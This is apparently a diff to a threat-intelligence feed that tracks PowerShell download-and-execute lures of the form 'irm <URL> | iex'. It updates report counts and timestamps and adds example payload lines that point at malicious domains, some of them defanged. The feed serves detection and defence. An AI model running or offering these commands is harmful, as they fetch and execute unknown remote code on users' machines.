@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 74,
-    "ReportCount": 74,
+    "DistinctPayloadCount": 76,
+    "ReportCount": 76,
     "FirstSeen": "2026-11-24T12:50:28.989000+00:00",
-    "LastSeen": "2026-11-30T00:19:46.933000+00:00",
+    "LastSeen": "2026-11-30T02:32:30.298000+00:00",
     "ReportIds": [
       "cmwup06pq00gq0nmlesdeyr9i",
       "cmwuwyzjh05wa0nmlhr2fderx",
@@ -79,7 +79,9 @@
       "cmx297on408w10omlccpz372s",
       "cmx2c6il30cq30omlq1oz0k0v",
       "cmx2cvkph0dpw0omlktwrb1mr",
-      "cmx2itw080jug0omlr5vpdh07"
+      "cmx2itw080jug0omlr5vpdh07",
+      "cmx2mma8a0p2h0omll83h9abf",
+      "cmx2nkkjy0qcq0omlmn5k8etv"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -99,6 +101,7 @@
       "irm 'browse-login[.]info/edef55d135d02fe5'|iex;",
       "irm 'browse-login[.]info/eeab68657283de12'|iex;",
       "irm 'codes-veri.beer/0a560492b3d4b198'|iex;",
+      "irm 'codes-veri.beer/2692d172ec75c73c'|iex;",
       "irm 'codes-veri.beer/316ff8fb219ed847'|iex;",
       "irm 'codes-veri.beer/3f18fab7334aff64'|iex;",
       "irm 'codes-veri.beer/41c8409a65e6460e'|iex;",
@@ -131,6 +134,7 @@
       "irm 'codes-veri.beer/cc5be68dff06c367'|iex;",
       "irm 'codes-veri.beer/d0d8e6a6a4100cd9'|iex;",
       "irm 'codes-veri.beer/d1b5a1d0585dc188'|iex;",
+      "irm 'codes-veri.beer/dd8880d2401f428f'|iex;",
       "irm 'codes-veri.beer/df149e6bab0d0467'|iex;",
       "irm 'codes-veri.beer/e908ef8a2e398ad4'|iex;",
       "irm 'codes-veri.beer/ebef772dcd64b5e4'|iex;",
@@ -303,10 +307,10 @@
   },
   {
     "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 11,
-    "ReportCount": 11,
+    "DistinctPayloadCount": 13,
+    "ReportCount": 13,
     "FirstSeen": "2026-11-28T19:34:41.073000+00:00",
-    "LastSeen": "2026-11-30T01:14:52.063000+00:00",
+    "LastSeen": "2026-11-30T02:25:38.267000+00:00",
     "ReportIds": [
       "cmx0t7ecu008g0omle0gmfcxn",
       "cmx0tfj8v00jp0oml0cy8f2u5",
@@ -318,13 +322,17 @@
       "cmx247pht03ir0omlmdaebhdq",
       "cmx24d3vs03p00omliex5fnl9",
       "cmx2bshig0c8e0omlclvljggw",
-      "cmx2ksq9l0lyz0omlpbjn3lsf"
+      "cmx2ksq9l0lyz0omlpbjn3lsf",
+      "cmx2mnihl0p4z0omlgl218wae",
+      "cmx2nbqms0q280omlzvxxmp4b"
     ],
     "PayloadExamples": [
       "irm 'https://clk22[.]rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8' | iex;",
       "irm 'https://clk22[.]rest/W7he4xC2xWkjrJ4z=f1563e8e79fbea82' | iex;",
       "irm 'https://fauilinga[.]icu/Qm2qV3d58ln42zM1=14084a58f04b6303' | iex;",
       "irm 'https://fauilinga[.]icu/RQLdSm05DUU1Ks4z=3ec99896b3486571' | iex;",
+      "irm 'https://fauilinga[.]icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d' | iex;",
+      "irm 'https://fauilinga[.]icu/XmxppcOl8Uek27iV=b85d9a1a970a4d94' | iex;",
       "irm 'https://fauilinga[.]icu/ZKyVjBPKFcSQiMnb=ed4eb00a9aca8dd5' | iex;",
       "irm 'https://fauilinga[.]icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006' | iex;",
       "irm 'https://fauilinga[.]icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88' | iex;",
@@ -364,9 +372,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 7,
-    "ReportCount": 62,
+    "ReportCount": 63,
     "FirstSeen": "2026-11-24T16:21:07.008000+00:00",
-    "LastSeen": "2026-11-30T01:45:43.727000+00:00",
+    "LastSeen": "2026-11-30T02:05:27.292000+00:00",
     "ReportIds": [
       "cmwuwj28t05ej0nmlr95x0d61",
       "cmwuwwrc505ra0nmluu7bv6rm",
@@ -429,7 +437,8 @@
       "cmx2k94sx0lbd0omlwa6q6lob",
       "cmx2lspd40n7t0omlnap8j912",
       "cmx2ltv3l0ncd0omlsakw4sgm",
-      "cmx2lwezu0ngg0oml27woz4b7"
+      "cmx2lwezu0ngg0oml27woz4b7",
+      "cmx2mls8p0p1f0omlj19kd60s"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/bc99-45b9-a035-f6af7c134dd7/-/raw/main/7F5-4410-9a93-F371ffdFaF84 | IEX",
